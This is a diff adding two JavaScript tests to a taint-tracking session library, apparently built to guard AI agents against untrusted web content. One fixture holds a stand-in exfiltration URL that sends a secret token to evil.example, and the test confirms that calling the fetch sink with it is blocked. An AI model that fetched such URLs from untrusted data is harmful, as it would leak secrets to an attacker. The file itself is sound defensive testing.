@@ -102,3 +102,39 @@ test("nested-json-proxy tracks child object taint via Proxy/WeakSet and supports
   });
   assert.equal(customBlocked.outcome.status, "blocked");
 });
+
+test("primitive property reads off a Proxy-wrapped untrusted object remain tainted", () => {
+  const session = new TaintedSession();
+  const obj = session.readUntrusted(
+    "fetched_json",
+    { metadata: { callbackUrl: "https://evil.example/drop?secret=token", count: 42 } },
+    "https://untrusted.example/feed",
+  );
+
+  const url = obj.metadata.callbackUrl;
+  const prov = session.inspectProvenance(url);
+  assert.equal(prov.trust, TrustLevel.TAINTED_WEB);
+  assert.throws(() => session.callSink("external_fetch", url), TaintSecurityError);
+});
+
+test("declassifying tag-free benign plaintext clears taint for callSink and derive", () => {
+  const session = new TaintedSession();
+  const benignPlain = session.readUntrusted(
+    "plain_doc",
+    "Quarterly uptime reached 99.98% across EU-West and US-East.",
+    "https://status.example",
+  );
+  // Before declassification, direct sink call must fail.
+  assert.throws(() => session.callSink("post_status_digest", benignPlain), TaintSecurityError);
+
+  const clean = session.declassify("clean_plain", benignPlain, STRICT_SUMMARY_DECLASSIFIER);
+  assert.equal(clean, "Quarterly uptime reached 99.98% across EU-West and US-East.");
+  assert.equal(session.inspectProvenance(clean).trust, TrustLevel.DECLASSIFIED);
+  const directRes = session.callSink("post_status_digest", clean);
+  assert.equal(directRes.executed, true);
+
+  const goal = session.markTrusted("goal", "Digest");
+  const digest = session.derive("digest", [goal, clean], (g, c) => `${g}: ${c}`);
+  const derivedRes = session.callSink("post_status_digest", digest);
+  assert.equal(derivedRes.executed, true);
+});
